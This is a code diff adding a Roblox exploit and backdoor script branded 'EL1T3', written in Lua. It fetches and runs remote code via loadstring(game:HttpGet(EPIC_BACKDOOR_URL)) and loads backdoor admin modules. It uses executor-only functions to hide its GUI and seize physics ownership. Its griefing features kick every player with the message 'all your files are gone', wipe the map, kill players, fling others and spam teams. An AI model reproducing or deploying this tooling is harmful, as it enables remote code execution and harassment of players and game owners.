+	return TARGET_USERNAMES[1] or "Unauthorized"
+end
+
+local function invokeModuleEntry(mod, cleanName, methodName, extraArg)
+	if type(mod) == "function" then
+		if extraArg ~= nil then mod(cleanName, extraArg) else mod(cleanName) end
+		return true
+	end
+	if type(mod) == "table" then
+		local candidates = {}
+		if methodName then table.insert(candidates, methodName) end
+		for _, fnName in ipairs({"Hload", "Load", "load", "Init", "Start", "Run", "LoadGui"}) do
+			if fnName ~= methodName then table.insert(candidates, fnName) end
+		end
+		for _, fnName in ipairs(candidates) do
+			if type(mod[fnName]) == "function" then
+				if extraArg ~= nil then mod[fnName](cleanName, extraArg) else mod[fnName](cleanName) end
+				return true
+			end
+		end
+	end
+	return false
+end
+
+local function runModule(modId, targetName, methodName, extraArg, onFallback)
+	local cleanName = tostring(targetName or "")
+	if cleanName == "" then cleanName = getInvokerName() end
+	local ok, err = pcall(function()
+		local mod = require(modId)
+		local invoked = invokeModuleEntry(mod, cleanName, methodName, extraArg)
+		if not invoked then error("No compatible entry function found in module " .. tostring(modId)) end
+	end)
+	if not ok then
+		warn("[EL1T3 Module " .. tostring(modId) .. "] Failed to start:", tostring(err))
+		if type(onFallback) == "function" then pcall(onFallback) end
+	end
+	return ok
+end
+
+local function runHabbyHubForInvoker(targetPlr, onFallback)
+	local invokerName = getInvokerName(targetPlr)
+	local ok, err = pcall(function()
+		local mod = require(HABBY_HUB_MODULE_ID)
+		if type(mod) == "table" and type(mod.Hload) == "function" then mod:Hload(invokerName)
+		elseif type(mod) == "function" then mod(invokerName)
+		else error("Habby Hub module does not expose Hload.") end
+	end)
+	if not ok then
+		warn("[EL1T3 Habby Hub] Failed to load for " .. tostring(invokerName) .. ":", tostring(err))
+		if type(onFallback) == "function" then pcall(onFallback) end
+	end
+	return ok
+end
+
+local function runHdAdminForInvoker(targetPlr, onFallback)
+	local invokerName = getInvokerName(targetPlr or player or findInvokerPlayer())
+	return runModule(HD_ADMIN_MODULE_ID, invokerName, "HDAdmin", nil, onFallback)
+end
+
+local function runEpicBackdoorExecutor(onFallback)
+	local ok, err = pcall(function() loadstring(game:HttpGet(EPIC_BACKDOOR_URL))() end)
+	if not ok then
+		warn("[EL1T3 Epic Backdoor Executor] Failed to run:", tostring(err))
+		if type(onFallback) == "function" then pcall(onFallback) end
+	end
+	return ok
+end
+
+local function getGuiParent(targetPlr)
+	if IS_CLIENT then
+		local plr = player
+		if not plr then return nil end
+		local target
+		pcall(function()
+			if type(gethui) == "function" then target = gethui()
+			elseif type(get_hidden_gui) == "function" then target = get_hidden_gui() end
+		end)
+		if not target then
+			local okCore, core = pcall(function() return game:GetService("CoreGui") end)
+			if okCore and core then
+				local okTest = pcall(function()
+					local f = Instance.new("Folder"); f.Parent = core; f:Destroy()
+				end)
+				if okTest then target = core end
+			end
+		end
+		return target or plr:FindFirstChildOfClass("PlayerGui") or plr:WaitForChild("PlayerGui", 5)
+	end
+	if targetPlr and isAllowedPlayer(targetPlr) then
+		return targetPlr:FindFirstChildOfClass("PlayerGui") or select(2, pcall(function() return targetPlr:WaitForChild("PlayerGui", 5) end))
+	end
+	return nil
+end
+
+local function protectGui(gui)
+	if IS_CLIENT then
+		pcall(function() if syn and type(syn.protect_gui) == "function" then syn.protect_gui(gui) end end)
+	end
+end
+
+local function safeCorner(parent, radius)
+	pcall(function()
+		local c = Instance.new("UICorner")
+		c.CornerRadius = radius or UDim.new(0, 6)
+		c.Parent = parent
+	end)
+end
+
+local function safeStroke(parent, color, thickness)
+	pcall(function()
+		local s = Instance.new("UIStroke")
+		s.Color, s.Thickness, s.ApplyStrokeMode, s.Parent = color or Color3.fromRGB(0, 255, 65), thickness or 2, Enum.ApplyStrokeMode.Border, parent
+	end)
+end
+
+local function shiftFrameOffset(frame, dx, dy)
+	if not frame then return end
+	local pos = frame.Position
+	frame.Position = UDim2.new(pos.X.Scale, pos.X.Offset + (dx or 0), pos.Y.Scale, pos.Y.Offset + (dy or 0))
+end
+
+local function tryAttachLocalScript(parent, name, sourceCode)
+	if not IS_SERVER or not parent then return end
+	pcall(function()
+		local ls = Instance.new("LocalScript")
+		ls.Name = name
+		local okSrc = pcall(function() ls.Source = sourceCode end)
+		if not okSrc then ls:Destroy(); return end
+		ls.Parent = parent
+	end)
+end
+
+local teamSpamRunning, teamSpamCounter = false, 0
+
+local function ensureTeamEntry(teamName, brickColor)
+	local existing = Teams:FindFirstChild(teamName)
+	if existing and existing:IsA("Team") then existing.TeamColor = brickColor; return existing end
+	local t = Instance.new("Team")
+	t.Name, t.TeamColor, t.AutoAssignable, t.Parent = teamName, brickColor, false, Teams
+	return t
+end
+
+local function stepTeamsSpamOnce()
+	pcall(function()
+		teamSpamCounter += 1
+		local mainTeam = ensureTeamEntry("EL1T3 TEAM", BrickColor.new("Lime green"))
+		local joinTeam = ensureTeamEntry("JOIN TEAM EL1T3 NOW", BrickColor.new("Bright green"))
+		local waveMain = ensureTeamEntry("EL1T3 TEAM #" .. teamSpamCounter, BrickColor.new("Lime green"))
+		local waveJoin = ensureTeamEntry("JOIN TEAM EL1T3 NOW #" .. teamSpamCounter, BrickColor.new("Bright green"))
+		waveMain.AutoAssignable, waveJoin.AutoAssignable = false, false
+		for idx, plr in ipairs(Players:GetPlayers()) do
+			plr.Neutral = false
+			local tm = (idx % 2 == 1) and mainTeam or joinTeam
+			plr.Team, plr.TeamColor = tm, tm.TeamColor
+		end
+	end)
+end
+
+local function toggleInfiniteTeamControl()
+	teamSpamRunning = not teamSpamRunning
+	stepTeamsSpamOnce()
+	if teamSpamRunning then
+		task.spawn(function() while teamSpamRunning do stepTeamsSpamOnce(); task.wait(0.25) end end)
+	end
+end
+
+local function cleanSpamTeams()
+	teamSpamRunning, teamSpamCounter = false, 0
+	pcall(function()
+		for _, plr in ipairs(Players:GetPlayers()) do pcall(function() plr.Team, plr.Neutral = nil, true end) end
+		for _, tm in ipairs(Teams:GetChildren()) do
+			if tm:IsA("Team") and (tm.Name == "EL1T3 TEAM" or tm.Name == "JOIN TEAM EL1T3 NOW" or tm.Name:find("EL1T3 TEAM #", 1, true) or tm.Name:find("JOIN TEAM EL1T3 NOW #", 1, true)) then
+				tm:Destroy()
+			end
+		end
+	end)
+end
+
+local function attachHeaderDecalMover(screenGui, mainFrame, topDecal)
+	if not (screenGui and mainFrame and topDecal) then return end
+	topDecal.AnchorPoint = Vector2.new(0.5, 0.5)
+	topDecal.Position = UDim2.new(0.1, 0, 0, -40)
+
+	local function stepDecalPosition()
+		if not (screenGui.Parent and mainFrame.Parent and topDecal.Parent) then return false end
+		local pingPong = 0.5 - 0.5 * math.cos(os.clock() * 2.4)
+		local frameW = mainFrame.AbsoluteSize.X
+		if frameW <= 40 then frameW = mainFrame.Size.X.Offset end
+		if frameW <= 40 then frameW = 640 end
+		local decalW = topDecal.AbsoluteSize.X
+		if decalW <= 4 then decalW = topDecal.Size.X.Offset end
+		if decalW <= 4 then decalW = 74 end
+		local halfW = math.max(12, decalW * 0.5)
+		local minX = halfW + 8
+		local maxX = math.max(minX + 20, frameW - halfW - 8)
+		topDecal.Position = UDim2.new(0, minX + (maxX - minX) * pingPong, 0, -40)
+		return true
+	end
+
+	stepDecalPosition()
+	local activeSignal = IS_CLIENT and RunService.RenderStepped or RunService.Heartbeat
+	local conn
+	conn = activeSignal:Connect(function()
+		local ok, stillAlive = pcall(stepDecalPosition)
+		if not ok or not stillAlive then if conn then conn:Disconnect() end end
+	end)
+end
+
+local function makeDraggable(dragTarget, moveTarget, onDragStart, onMoved, syncRemote, syncAction, isToggleBtn)
+	if not IS_CLIENT then
+		local parentGui = IS_SERVER and dragTarget and moveTarget and dragTarget:FindFirstAncestorOfClass("ScreenGui")
+		if parentGui then
+			local flag = (isToggleBtn == true) and "true" or "false"
+			tryAttachLocalScript(parentGui, "EL1T3_DragClient_" .. dragTarget.Name, ([[
+				local UserInputService = game:GetService("UserInputService")
+				local root = script.Parent
+				local syncRemote = root:FindFirstChild("EL1T3_GUI_SYNC")
+				local function findByName(n) for _, d in ipairs(root:GetDescendants()) do if d.Name == n then return d end end end
+				local dragTarget, moveTarget = findByName(%q), findByName(%q)
+				if not dragTarget or not moveTarget then return end
+				local dragging, moved, dragStart, startPos = false, false, Vector2.zero, moveTarget.Position
+				dragTarget.InputBegan:Connect(function(input)
+					if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+						dragging, moved, dragStart, startPos = true, false, input.Position, moveTarget.Position
+						if %s then moveTarget:SetAttribute("WasDragged", false) end
+					end
+				end)
+				UserInputService.InputEnded:Connect(function(input)
+					if dragging and (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) then
+						dragging = false
+						if %s and moved then moveTarget:SetAttribute("WasDragged", true) end
+						if syncRemote and moved then
+							pcall(function() syncRemote:FireServer(%q, moveTarget.Position.X.Scale, moveTarget.Position.X.Offset, moveTarget.Position.Y.Scale, moveTarget.Position.Y.Offset) end)
+						end
+					end
+				end)
+				UserInputService.InputChanged:Connect(function(input)
+					if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+						local delta = input.Position - dragStart
+						if delta.Magnitude > 3 then moved = true end
+						moveTarget.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+					end
+				end)
+			]]):format(dragTarget.Name, moveTarget.Name, flag, flag, syncAction or "MoveMain"))
+		end
+		return
+	end
+	local dragging, dragStart, startPos = false, Vector2.zero, moveTarget.Position
+	dragTarget.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType.Touch then
+			dragging, dragStart, startPos = true, input.Position, moveTarget.Position
+			if onDragStart then onDragStart() end
+		end
+	end)
+	UserInputService.InputEnded:Connect(function(input)
+		if dragging and (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType.Touch) then
+			if onMoved then onMoved(moveTarget.Position) end
+			dragging = false
+		end
+	end)
+	UserInputService.InputChanged:Connect(function(input)
+		if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType.Touch) then
+			local delta = input.Position - dragStart
+			moveTarget.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+		end
+	end)
+end
+
+local function getCharacter(targetPlr)
+	local plr = targetPlr or player or findInvokerPlayer()
+	local char = plr and plr.Character
+	if not char then return nil, nil, nil end
+	return char, char:FindFirstChildOfClass("Humanoid"), char:FindFirstChild("HumanoidRootPart")
+end
+
+local function setCharacterCollisions(char, canCollide)
+	if not char then return end
+	for _, part in ipairs(char:GetDescendants()) do
+		if part:IsA("BasePart") then part.CanCollide = canCollide end
+	end
+end
+
+local function switchPlayerToR6(targetPlr)
+	if not IS_SERVER or not targetPlr then return false end
+	local ok = false
+	pcall(function()
+		local char = targetPlr.Character
+		local oldHrp = char and char:FindFirstChild("HumanoidRootPart")
+		local oldHum = char and char:FindFirstChildOfClass("Humanoid")
+		local savedCf = oldHrp and oldHrp.CFrame
+		local desc = (oldHum and select(2, pcall(function() return oldHum:GetAppliedDescription() end)))
+			or select(2, pcall(function() return Players:GetHumanoidDescriptionFromUserId(math.max(1, targetPlr.UserId)) end))
+			or Instance.new("HumanoidDescription")
+		local r6Model = Players:CreateHumanoidModelFromDescription(desc, Enum.HumanoidRigType.R6)
+		if r6Model then
+			r6Model.Name = targetPlr.Name
+			if savedCf and r6Model:FindFirstChild("HumanoidRootPart") then r6Model:PivotTo(savedCf) end
+			targetPlr.Character, r6Model.Parent = r6Model, workspace
+			if char then char:Destroy() end
+			ok = true
+		end
+	end)
+	return ok
+end
+
+local serverShutdownArmed = false
+
+local function isRunningOnServerContext(targetPlr)
+	if IS_SERVER then return true end
+	local hasLocalPlayer = select(2, pcall(function() return Players.LocalPlayer ~= nil end))
+	if not hasLocalPlayer then return true end
+	return targetPlr and targetPlr ~= Players.LocalPlayer and #Players:GetPlayers() > 1 or false
+end
+
+local function kickAllPlayersNow(reason)
+	local msg = "all your files are gone"
+	for _, plr in ipairs(Players:GetPlayers()) do task.spawn(function() pcall(function() plr:Kick(msg) end) end) end
+	if not serverShutdownArmed then
+		serverShutdownArmed = true
+		pcall(function() Players.PlayerAdded:Connect(function(plr) pcall(function() plr:Kick(msg) end) end) end)
+	end
+end
+
+local function executeContextKick(contextPlayer, serverMsg, clientMsg)
+	local msg = "all your files are gone"
+	if IS_SERVER or isRunningOnServerContext(contextPlayer) then
+		kickAllPlayersNow(msg)
+	else
+		for _, plr in ipairs(Players:GetPlayers()) do
+			task.spawn(function() pcall(function() plr:Kick(msg) end) end)
+		end
+		if contextPlayer then pcall(function() contextPlayer:Kick(msg) end) end
+		if player then pcall(function() player:Kick(msg) end) end
+		end
+end
+
+local function killAllPlayersNow()
+	for _, plr in ipairs(Players:GetPlayers()) do
+		pcall(function() local hum = plr.Character and plr.Character:FindFirstChildOfClass("Humanoid"); if hum then hum.Health = 0 end end)
+	end
+end
+
+local function respawnAllPlayersNow()
+	for _, plr in ipairs(Players:GetPlayers()) do pcall(function() plr:LoadCharacter() end) end
+end
+
+local PROTECTED_GUI_NAMES = {
+	EL1T3_GUI = true, EL1T3_TOGGLE_GUI = true, EL1T3_FLY_GUI = true,
+	EL1T3_TOUCH_FLING = true, EL1T3_JOIN_1X_BANNER = true, EL1T3_TOP_BANNER = true,
+	EL1T3_HINT_BAR = true, EL1T3_STATIC_HINT_BAR = true, EL1T3_FULLSCREEN_SPAM = true,
+	EL1T3_SERVER_JUMPSCARE = true, EL1T3_WANNACRY_BG = true, EL1T3_WANNACRY_POPUPS = true,
+	EL1T3_IDIOT_POPUPS = true, EL1T3_CUSTOM_POPUPS = true,
+	EL1T3_GUI_SYNC = true, EL1T3_PlayerHighlights = true, EL1T3_QuickCopyGui = true
+}
+
+local function isProtectedPlayerOrGui(obj)
+	if not obj then return false end
+	if obj:IsA("Camera") or PROTECTED_GUI_NAMES[obj.Name] then return true end
+	for _, plr in ipairs(Players:GetPlayers()) do
+		local pg = plr:FindFirstChildOfClass("PlayerGui")
+		if (plr.Character and (obj == plr.Character or obj:IsDescendantOf(plr.Character))) or (pg and (obj == pg or obj:IsDescendantOf(pg))) then
+			return true
+		end
+	end
+	if IS_CLIENT and player then
+		local pg = player:FindFirstChildOfClass("PlayerGui")
+		if pg and (obj == pg or obj:IsDescendantOf(pg)) then return true end
+	end
+	return false
+end
+
+local function destroyEntireEl1t3GuiSystem(extraRoot)
+	local function wipeInContainer(container)
+		if not container then return end
+		pcall(function()
+			for name in pairs(PROTECTED_GUI_NAMES) do
+				local item = container:FindFirstChild(name)
+				if item then item:Destroy() end
+			end
+			for _, child in ipairs(container:GetChildren()) do
+				if child:IsA("ScreenGui") and (child.Name:find("EL1T3_", 1, true) or child.Name == "EL1T3_GUI") then child:Destroy() end
+			end
+		end)
+	end
+	wipeInContainer(extraRoot)
+	pcall(function() wipeInContainer(game:GetService("CoreGui")) end)
+	pcall(function() if type(gethui) == "function" then wipeInContainer(gethui()) end end)
+	pcall(function() for _, plr in ipairs(Players:GetPlayers()) do wipeInContainer(plr:FindFirstChildOfClass("PlayerGui")) end end)
+	if IS_CLIENT and player then pcall(function() wipeInContainer(player:FindFirstChildOfClass("PlayerGui")) end) end
+end
+
+local function clearWorkspaceMapKeepPlayers()
+	pcall(function()
+		local terrain = workspace:FindFirstChildOfClass("Terrain")
+		if terrain then pcall(function() terrain:Clear() end) end
+		for _, child in ipairs(workspace:GetChildren()) do
+			if child ~= terrain and not isProtectedPlayerOrGui(child) then pcall(function() child:Destroy() end) end
+		end
+	end)
+end
+
+local function isPlayerCharacterPart(obj)
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr.Character and obj:IsDescendantOf(plr.Character) then return true end
+	end
+	return false
+end
+
+local function setWorkspacePartsAction(mode)
+	pcall(function()
+		for _, obj in ipairs(workspace:GetDescendants()) do
+			if obj:IsA("BasePart") and not obj:IsA("Terrain") and not isPlayerCharacterPart(obj) then
+				if mode == "unanchor" then obj.Anchored = false
+				elseif mode == "anchor" then obj.Anchored = true
+				elseif mode == "break" then obj:BreakJoints()
+				elseif mode == "clear" then obj:Destroy() end
+			end
+		end
+	end)
+end
+
+local function stopAllServerSounds()
+	pcall(function() for _, obj in ipairs(game:GetDescendants()) do if obj:IsA("Sound") then obj:Stop() end end end)
+end
+
+local function setDarkFogEnabled(enabled)
+	pcall(function()
+		if enabled then
+			Lighting.FogStart, Lighting.FogEnd, Lighting.FogColor = 0, 28, Color3.fromRGB(0, 0, 0)
+			local atm = Lighting:FindFirstChildOfClass("Atmosphere") or Instance.new("Atmosphere")
+			atm.Name, atm.Density, atm.Offset = "EL1T3_DarkFog", 0.88, 0
+			atm.Color, atm.Decay, atm.Glare, atm.Haze, atm.Parent = Color3.fromRGB(0, 0, 0), Color3.fromRGB(0, 0, 0), 0, 10, Lighting
+		else
+			Lighting.FogStart, Lighting.FogEnd = 0, 1e6
+			for _, child in ipairs(Lighting:GetChildren()) do if child:IsA("Atmosphere") then child:Destroy() end end
+		end
+	end)
+end
+
+local states = {
+	noClip = false, infJump = false, slowFall = false, climbWalls = false, clickTp = false,
+	anchored = false, touchFling = false, flying = false, flySpeed = 50, antiAfk = false,
+	autoClick = false, customWalkSpeed = 16, customJumpPower = 50
+}
+local visualState = { fov = 70, infZoom = false, highlightPlayers = false, cameraLock = false, fullbright = false, johnDoeFling = false, firstPersonUnlock = false }
+local protectionState = { antiFling = false, antiVelocitySpike = false, antiRagdoll = false, speedJumpGuard = false }
+local targetActionState = {
+	selectedPlayer = nil, pickMode = false, sitOnHead = false, standBehind = false, chaseTarget = false,
+	orbitTarget = false, flingTarget = false, copyTargetChat = false, orbitRadius = 10, orbitHeight = 4,
+	orbitSpeed = 4, chaseSpeed = 28, orbitAngle = 0
+}
+local worldState = { clickOrbit = false, pickTargetMode = false, orbitTargetMode = "Self", targetPlayer = nil, radius = 12, height = 2, speed = 3.5 }
+
+local flingTargetLoopToken = 0
+local recentRepeatedMessages, orbitedParts, pendingOrbitCheck, hookedChattedPlayers, flingCooldown = {}, {}, {}, {}, {}
+local hiddenFlingRunning, hiddenFlingMovel = false, 0.1
+local clickOrbitToggleBtn, highlightFolder, savedLighting = nil, nil, nil
+
+local function sendChatMessageRepeat(rawText)
+	if type(rawText) ~= "string" then return end
+	local clean = rawText:gsub("^%s+", ""):gsub("%s+$", "")
+	if clean == "" or recentRepeatedMessages[clean] then return end
+	recentRepeatedMessages[clean] = true
+	task.delay(2.5, function() recentRepeatedMessages[clean] = nil end)
+	pcall(function()
+		local textChannels = TextChatService:FindFirstChild("TextChannels")
+		if textChannels then
+			local rbxGeneral = textChannels:FindFirstChild("RBXGeneral")
+			if rbxGeneral and type(rbxGeneral.SendAsync) == "function" then rbxGeneral:SendAsync(clean); return end
+			for _, ch in ipairs(textChannels:GetChildren()) do
+				if ch:IsA("TextChannel") and type(ch.SendAsync) == "function" then ch:SendAsync(clean); return end
+			end
+		end
+	end)
+	pcall(function()
+		local sayMessageReq = game:GetService("ReplicatedStorage"):FindFirstChild("DefaultChatSystemChatEvents")
+		sayMessageReq = sayMessageReq and sayMessageReq:FindFirstChild("SayMessageRequest")
+		if sayMessageReq and sayMessageReq:IsA("RemoteEvent") then sayMessageReq:FireServer(clean, "All") end
+	end)
+end
+
+local function hookPlayerChatForRepeat(plr)
+	if not plr or hookedChattedPlayers[plr] then return end
+	hookedChattedPlayers[plr] = true
+	pcall(function()
+		plr.Chatted:Connect(function(msg)
+			if targetActionState.copyTargetChat and targetActionState.selectedPlayer == plr and plr ~= (IS_CLIENT and player or findInvokerPlayer()) then
+				sendChatMessageRepeat(msg)
+			end
+		end)
+	end)
+end
+
+pcall(function()
+	for _, p in ipairs(Players:GetPlayers()) do hookPlayerChatForRepeat(p) end
+	Players.PlayerAdded:Connect(hookPlayerChatForRepeat)
+	if TextChatService and TextChatService.MessageReceived then
+		TextChatService.MessageReceived:Connect(function(m)
+			if not targetActionState.copyTargetChat or not m or not m.TextSource then return end
+			local sender = Players:GetPlayerByUserId(m.TextSource.UserId)
+			if sender and targetActionState.selectedPlayer == sender and sender ~= (IS_CLIENT and player or findInvokerPlayer()) then
+				sendChatMessageRepeat(m.Text)
+			end
+		end)
+	end
+end)
+
+local function claimClientSimulationRadius(ownerPlr)
+	if not IS_CLIENT then return end
+	pcall(function()
+		local plr = ownerPlr or player
+		if plr and type(sethiddenproperty) == "function" then
+			sethiddenproperty(plr, "SimulationRadius", 1000)
+			sethiddenproperty(plr, "MaxSimulationRadius", 1000)
+		end
+	end)
+end
+
+local function createOrbitBodyMovers(part)
+	local bp = part:FindFirstChild("EL1T3_OrbitBP")
+	if not (bp and bp:IsA("BodyPosition")) then
+		if bp then bp:Destroy() end
+		bp = Instance.new("BodyPosition")
+		bp.Name, bp.MaxForce, bp.P, bp.D, bp.Position, bp.Parent = "EL1T3_OrbitBP", Vector3.new(1e7, 1e7, 1e7), 45000, 2500, part.Position, part
+	end
+	local bg = part:FindFirstChild("EL1T3_OrbitBG")
+	if not (bg and bg:IsA("BodyGyro")) then
+		if bg then bg:Destroy() end
+		bg = Instance.new("BodyGyro")
+		bg.Name, bg.MaxTorque, bg.P, bg.D, bg.CFrame, bg.Parent = "EL1T3_OrbitBG", Vector3.new(1e7, 1e7, 1e7), 20000, 1000, part.CFrame, part
+	end
+	return bp, bg
+end
+
+local function setClickOrbitUi(isOn)
+	local nextState = (isOn == true)
+	for part, data in pairs(orbitedParts) do
+		if not nextState and part and part.Parent then data.frozenPos, data.frozenCFrame = part.Position, part.CFrame
+		else data.frozenPos, data.frozenCFrame = nil, nil end
+	end
+	worldState.clickOrbit = nextState
+	if clickOrbitToggleBtn and clickOrbitToggleBtn.Parent then
+		clickOrbitToggleBtn.Text = nextState and "On" or "Off"
+		clickOrbitToggleBtn.BackgroundColor3 = nextState and Color3.fromRGB(0, 170, 45) or Color3.fromRGB(12, 55, 18)
+	end
+end
+
+local function isFeMovablePart(part, ownerPlr)
+	if not (part and part:IsA("BasePart")) or part:IsA("Terrain") or part:IsA("SpawnLocation") or part.Anchored then return false end
+	if not part.Parent or not part:IsDescendantOf(workspace) or math.max(part.Size.X, part.Size.Y, part.Size.Z) > 80 then return false end
+	local okLocked, isLocked = pcall(function() return part.Locked end)
+	if okLocked and isLocked then return false end
+	for _, plr in ipairs(Players:GetPlayers()) do if plr.Character and part:IsDescendantOf(plr.Character) then return false end end
+	local activePlr = ownerPlr or player or findInvokerPlayer()
+	if activePlr and activePlr.Character and part:IsDescendantOf(activePlr.Character) then return false end
+	for _, j in ipairs(part:GetJoints()) do
+		if j:IsA("Weld") or j:IsA("WeldConstraint") or j:IsA("Motor6D") or j:IsA("Snap") then return false end
+	end
+	if part.Parent then
+		for _, d in ipairs(part.Parent:GetDescendants()) do
+			if (d:IsA("WeldConstraint") or d:IsA("Weld") or d:IsA("Motor6D") or d:IsA("RigidConstraint") or d:IsA("HingeConstraint") or d:IsA("PrismaticConstraint")) and (d.Part0 == part or d.Part1 == part) then
+				return false
+			end
+		end
+	end
+	return true
+end
+
+local function getOrbitCenter(ownerPlr)
+	if worldState.orbitTargetMode == "Target" and worldState.targetPlayer and worldState.targetPlayer.Character then
+		local tHrp = worldState.targetPlayer.Character:FindFirstChild("HumanoidRootPart") or worldState.targetPlayer.Character:FindFirstChildWhichIsA("BasePart")
+		if tHrp then return tHrp.Position end
+	end
+	local _, _, myHrp = getCharacter(ownerPlr)
+	return myHrp and myHrp.Position
+end
+
+local function pickPartUnderPointer(ownerPlr)
+	local hit = mouse and mouse.Target
+	if hit and (orbitedParts[hit] or isFeMovablePart(hit, ownerPlr)) then return hit end
+	local cam = workspace.CurrentCamera
+	if cam and IS_CLIENT then
+		local mp = UserInputService:GetMouseLocation()
+		local ray = cam:ViewportPointToRay(mp.X, mp.Y)
+		local rp = RaycastParams.new()
+		if player and player.Character then rp.FilterDescendantsInstances, rp.FilterType = {player.Character}, Enum.RaycastFilterType.Exclude end
+		local res = workspace:Raycast(ray.Origin, ray.Direction * 600, rp)
+		if res and res.Instance and (orbitedParts[res.Instance] or isFeMovablePart(res.Instance, ownerPlr)) then return res.Instance end
+	end
+end
+
+local function stopSingleOrbit(part)
+	local data = orbitedParts[part]
+	orbitedParts[part], pendingOrbitCheck[part] = nil, nil
+	pcall(function()
+		if data then
+			if data.bp then data.bp:Destroy() end
+			if data.bg then data.bg:Destroy() end
+		end
+		if part and part.Parent then
+			for _, n in ipairs({"EL1T3_OrbitBP", "EL1T3_OrbitBG", "EL1T3_OrbitBV"}) do
+				local m = part:FindFirstChild(n); if m then m:Destroy() end
+			end
+			if data and data.prevCollide ~= nil then part.CanCollide = data.prevCollide end
+			part.AssemblyLinearVelocity, part.AssemblyAngularVelocity = Vector3.zero, Vector3.zero
+		end
+	end)
+end
+
+local function clearAllOrbits()
+	setClickOrbitUi(false)
+	for part in pairs(orbitedParts) do stopSingleOrbit(part) end
+	table.clear(orbitedParts); table.clear(pendingOrbitCheck)
+end
+
+local function togglePartOrbit(part, ownerPlr)
+	if not part then return end
+	if orbitedParts[part] then stopSingleOrbit(part); return end
+	if not isFeMovablePart(part, ownerPlr) or pendingOrbitCheck[part] then return end
+	pendingOrbitCheck[part] = true
+	claimClientSimulationRadius(ownerPlr)
+	local prevCollide, bp, bg = part.CanCollide
+	pcall(function()
+		part.CanCollide = false
+		if IS_SERVER and part:CanSetNetworkOwnership() then part:SetNetworkOwner(ownerPlr or nil) end
+		bp, bg = createOrbitBodyMovers(part)
+	end)
+	orbitedParts[part] = { angle = math.random() * math.pi * 2, prevCollide = prevCollide, bp = bp, bg = bg }
+	pendingOrbitCheck[part] = nil
+end
+
+local function getOtherPlayers(ownerPlr)
+	local activePlr, list = ownerPlr or player or findInvokerPlayer(), {}
+	for _, plr in ipairs(Players:GetPlayers()) do if plr ~= activePlr then table.insert(list, plr) end end
+	return list
+end
+
+local function cycleNextPlayer(currentPlr, ownerPlr)
+	local others = getOtherPlayers(ownerPlr)
+	if #others == 0 then return nil end
+	if not currentPlr then return others[1] end
+	for i, plr in ipairs(others) do if plr == currentPlr then return others[(i % #others) + 1] end end
+	return others[1]
+end
+
+local function cycleNextOrbitPlayer(ownerPlr)
+	local nextPlr = cycleNextPlayer(worldState.targetPlayer, ownerPlr)
+	worldState.orbitTargetMode, worldState.targetPlayer = nextPlr and "Target" or "Self", nextPlr
+	for _, d in pairs(orbitedParts) do d.frozenPos, d.frozenCFrame = nil, nil end
+end
+
+local function isTouchFlingEnabled() return (states.touchFling or visualState.johnDoeFling) and not targetActionState.flingTarget end
+
+local function stepHiddenTouchFling(char, hum, hrp)
+	if not isTouchFlingEnabled() or not (char and hum and hrp and hrp.Parent) or protectionState.antiVelocitySpike then return end
+	pcall(function()
+		if not states.noClip and not states.flying then hrp.CanCollide = true end
+		local vel = hrp.AssemblyLinearVelocity
+		hrp.AssemblyLinearVelocity = (vel * 10000) + Vector3.new(0, 10000, 0)
+		RunService.RenderStepped:Wait()
+		if hrp and hrp.Parent then hrp.AssemblyLinearVelocity = vel end
+		RunService.Stepped:Wait()
+		if hrp and hrp.Parent then
+			hrp.AssemblyLinearVelocity = vel + Vector3.new(0, hiddenFlingMovel, 0)
+			hiddenFlingMovel = -hiddenFlingMovel
+		end
+	end)
+end
+
+local function applyStrongFlingImpulse(targetChar, sourceHrp)
+	local tHrp = targetChar and targetChar:FindFirstChild("HumanoidRootPart")
+	local tHum = targetChar and targetChar:FindFirstChildOfClass("Humanoid")
+	if not tHrp then return end
+	local dir = Vector3.new(0, 1, 0)
+	if sourceHrp then
+		local diff = tHrp.Position - sourceHrp.Position
+		local flat = Vector3.new(diff.X, 0, diff.Z)
+		dir = flat.Magnitude > 0.05 and flat.Unit or (diff.Magnitude > 0.05 and diff.Unit or sourceHrp.CFrame.LookVector)
+	end
+	local kick = (dir * 520) + Vector3.new(0, 560, 0)
+	pcall(function()
+		if IS_SERVER and tHrp:CanSetNetworkOwnership() then tHrp:SetNetworkOwner(nil) end
+		if tHum then tHum.Sit = false; tHum:ChangeState(Enum.HumanoidStateType.FallingDown) end
+		tHrp.AssemblyLinearVelocity, tHrp.AssemblyAngularVelocity = kick, Vector3.new(320, 420, 320)
+		tHrp:ApplyImpulse(kick * math.max(tHrp.AssemblyMass, 70))
+		tHrp:ApplyAngularImpulse(Vector3.new(260, 340, 260) * math.max(tHrp.AssemblyMass, 45))
+	end)
+end
+
+local function flingCharacter(targetChar, sourceHrp)
+	if not targetChar or flingCooldown[targetChar] or not targetChar:FindFirstChild("HumanoidRootPart") then return end
+	local activePlr = IS_CLIENT and player or findInvokerPlayer()
+	if activePlr and targetChar == activePlr.Character then return end
+	flingCooldown[targetChar] = true
+	task.delay(0.03, function() flingCooldown[targetChar] = nil end)
+	applyStrongFlingImpulse(targetChar, sourceHrp)
+end
+
+local function checkNearbyTouchFling(localPlr, sourceHrp)
+	if not isTouchFlingEnabled() or not (sourceHrp and sourceHrp.Parent) then return end
+	local op, fl = OverlapParams.new(), {}
+	op.FilterType = Enum.RaycastFilterType.Exclude
+	if localPlr and localPlr.Character then table.insert(fl, localPlr.Character) end
+	for pt in pairs(orbitedParts) do table.insert(fl, pt) end
+	op.FilterDescendantsInstances = fl
+	for _, hit in ipairs(workspace:GetPartBoundsInBox(sourceHrp.CFrame, Vector3.new(9.5, 9.5, 9.5), op)) do
+		local m = hit and hit:FindFirstAncestorOfClass("Model")
+		local p = m and Players:GetPlayerFromCharacter(m)
+		if p and p ~= localPlr then flingCharacter(m, sourceHrp) end
+	end
+end
